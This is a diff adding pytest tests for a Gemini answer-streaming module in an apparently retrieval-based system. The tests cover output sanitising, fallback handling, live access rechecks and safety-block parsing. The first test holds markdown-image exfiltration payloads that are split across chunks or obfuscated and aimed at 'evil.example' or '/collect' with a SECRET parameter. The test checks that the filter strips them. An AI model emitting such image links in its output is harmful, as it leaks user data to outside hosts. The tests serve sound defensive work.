@@ -147,3 +147,97 @@ def test_stream_gemini_tokens_raises_on_blocked_finish_reason_and_disables_trust
     with pytest.raises(RuntimeError, match="SAFETY"):
         asyncio.run(run_real_stream())
     assert seen_client_kwargs.get("trust_env") is False
+
+
+@pytest.mark.parametrize(
+    "chunks",
+    [
+        ["![a[b]]", "(/collect?d=SECRET)"],
+        ["![x]", "<b></b>", "(&#104;ttps://evil.example/?d=SECRET)"],
+        ["![x](/a(b)", "?leak=SECRET)"],
+    ],
+)
+def test_flush_safe_stream_text_blocks_nested_and_tag_interposed_bypasses(chunks: list[str]) -> None:
+    pending = ""
+    out: list[str] = []
+    for delta in chunks:
+        pending += delta
+        safe, pending = sa._flush_safe_stream_text(pending, final=False)
+        out.append(safe)
+    safe_tail, _ = sa._flush_safe_stream_text(pending, final=True)
+    out.append(safe_tail)
+    full = "".join(out).lower()
+    for bad in ("secret", "/collect", "evil.example", "!["):
+        assert bad not in full, f"{bad!r} leaked in {full!r}"
+
+
+def test_stream_answer_sse_no_answer_whitespace_fallback_recheck_and_partial_abort(monkeypatch) -> None:
+    monkeypatch.setenv("GEMINI_API_KEY", "fake-key")
+    monkeypatch.setenv("HRE_ANSWERER", "llm")
+
+    async def collect(gen):
+        return "".join([frame async for frame in gen])
+
+    # 1. NO_ANSWER followed by newline / trailing space must still become NOT_FOUND.
+    async def fake_na_nl(*args, **kwargs):
+        yield "NO_ANSWER"
+        yield "\n"
+
+    monkeypatch.setattr(sa, "stream_gemini_tokens", fake_na_nl)
+    chunks = [{"doc_id": "d1", "chunk_id": "d1#0", "text": "Allowed."}]
+    sse_na = asyncio.run(
+        collect(sa.stream_answer_sse(query="q", chunks=chunks, fallback_answer_fn=lambda q, c: "fallback"))
+    )
+    assert NOT_FOUND in sse_na and "NO_ANSWER" not in sse_na
+
+    # 2. Fallback after failed stream (before emitting tokens) must re-run live_recheck.
+    recheck_calls = 0
+
+    def revoking_recheck(cs):
+        nonlocal recheck_calls
+        recheck_calls += 1
+        return list(cs) if recheck_calls == 1 else []
+
+    async def fake_fail_early(*args, **kwargs):
+        if False:
+            yield ""
+        raise RuntimeError("boom")
+
+    monkeypatch.setattr(sa, "stream_gemini_tokens", fake_fail_early)
+    sse_fb = asyncio.run(
+        collect(
+            sa.stream_answer_sse(
+                query="q",
+                chunks=chunks,
+                fallback_answer_fn=lambda q, c: "LEAK" if c else "SAFE_EMPTY",
+                live_recheck=revoking_recheck,
+            )
+        )
+    )
+    assert recheck_calls == 2
+    assert "LEAK" not in sse_fb and NOT_FOUND in sse_fb
+
+    # 3. Failure after partial token must emit error/truncated and NOT append extractive text.
+    async def fake_partial_block(*args, **kwargs):
+        yield "Some safe prefix text and more "
+        raise RuntimeError("Gemini stream blocked: SPII")
+
+    monkeypatch.setattr(sa, "stream_gemini_tokens", fake_partial_block)
+    sse_part = asyncio.run(
+        collect(
+            sa.stream_answer_sse(
+                query="q",
+                chunks=chunks,
+                fallback_answer_fn=lambda q, c: "EXTRACTIVE_AFTER_BLOCK",
+            )
+        )
+    )
+    assert "event: error" in sse_part
+    assert "EXTRACTIVE_AFTER_BLOCK" not in sse_part
+
+
+def test_parse_gemini_sse_event_reads_prompt_feedback_block() -> None:
+    line = 'data: {"promptFeedback":{"blockReason":"SAFETY"}}'
+    text, reason = sa.parse_gemini_sse_event(line)
+    assert text == "" and reason == "SAFETY"
+
